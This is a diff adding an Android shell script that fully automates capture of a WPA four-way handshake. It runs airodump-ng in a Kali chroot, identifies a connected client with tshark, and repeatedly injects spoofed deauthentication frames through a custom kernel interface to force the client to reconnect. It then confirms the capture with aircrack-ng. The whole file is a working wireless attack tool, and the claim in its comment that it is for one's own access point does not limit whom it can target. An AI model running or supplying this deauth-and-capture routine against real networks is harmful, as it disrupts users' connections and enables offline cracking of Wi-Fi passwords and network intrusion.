@@ -1,0 +1,45 @@
+#!/system/bin/sh
+# hp_handshake <ap-bssid> [client-mac] - FULLY AUTOMATIC WPA 4-way capture on YOUR own AP.
+# SCC capture on mon0 + TARGETED deauth (src=AP, a known peer) to force a client's reconnect,
+# looped until the handshake lands. No manual toggling. Verify with tshark/aircrack-ng.
+AP="$1"; CLIENT="$2"
+K=/data/local/nhsystem/kali-arm64
+OUT=/sdcard/hp_hs
+alow=$(echo "$AP" | tr 'A-F' 'a-f')
+/data/adb/hp_scc_enter "$AP" >/dev/null 2>&1
+rm -f ${OUT}-*.cap ${OUT}-*.csv
+CH=$(iw dev wlan0 link 2>/dev/null | grep -oE "freq [0-9]+" | grep -oE "[0-9]+" | head -1)
+CH=$(( (CH-2407)/5 )); { [ "$CH" -ge 1 ] && [ "$CH" -le 14 ]; } 2>/dev/null || CH=3
+timeout 130 chroot "$K" /usr/sbin/airodump-ng --bssid "$AP" -c "$CH" -w "$OUT" mon0 >/dev/null 2>&1 &
+APID=$!
+sleep 6
+discover() {
+  CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1); [ -z "$CAP" ] && return
+  chroot "$K" /usr/bin/tshark -r "$CAP" -Y "wlan.fc.type==2" -T fields -e wlan.sa -e wlan.da 2>/dev/null \
+    | tr '\t' '\n' | tr 'A-F' 'a-f' | grep -vE "$alow|ff:ff:ff:ff:ff:ff|^01:00:5e|^33:33|^$" \
+    | sort | uniq -c | sort -rn | head -1 | grep -oE "([0-9a-f]{2}:){5}[0-9a-f]{2}"
+}
+hexmac() { echo "$1" | tr 'A-F' 'a-f' | sed 's/^/\\x/; s/:/\\x/g'; }
+fire() {
+  [ -z "$1" ] && return
+  D=$(hexmac "$1"); B=$(hexmac "$AP")
+  printf "\x00\xc0\x00\x00\x00${D}${B}${B}\x00\x00\x07\x00" > /data/local/tmp/hpd.bin
+  for r in 1 2 3 4; do dd if=/data/local/tmp/hpd.bin of=/proc/hp_shoot bs=4096 2>/dev/null; sleep 1; done
+}
+eapolcnt() { CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1); chroot "$K" /usr/bin/tshark -r "$CAP" -Y eapol 2>/dev/null | wc -l; }
+[ -z "$CLIENT" ] && CLIENT=$(discover)
+echo "[hp] target client: ${CLIENT:-<none found yet>} on $AP ch$CH"
+i=0; HIT=no
+while [ $i -lt 14 ]; do
+  [ -z "$CLIENT" ] && CLIENT=$(discover)
+  fire "$CLIENT"
+  n=$(eapolcnt)
+  echo "[hp] round $i: EAPOL so far=$n"
+  [ "${n:-0}" -ge 4 ] && { HIT=yes; break; }
+  i=$((i+1))
+done
+kill $APID 2>/dev/null; sleep 1
+CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1)
+echo "[hp] DONE client=$CLIENT EAPOL=$(eapolcnt) handshake=$HIT"
+echo "[hp] cap=$CAP"
+printf '\n' | chroot "$K" /usr/bin/aircrack-ng -b "$AP" "$CAP" 2>/dev/null | grep -iE "handshake|WPA|potential" | head -5
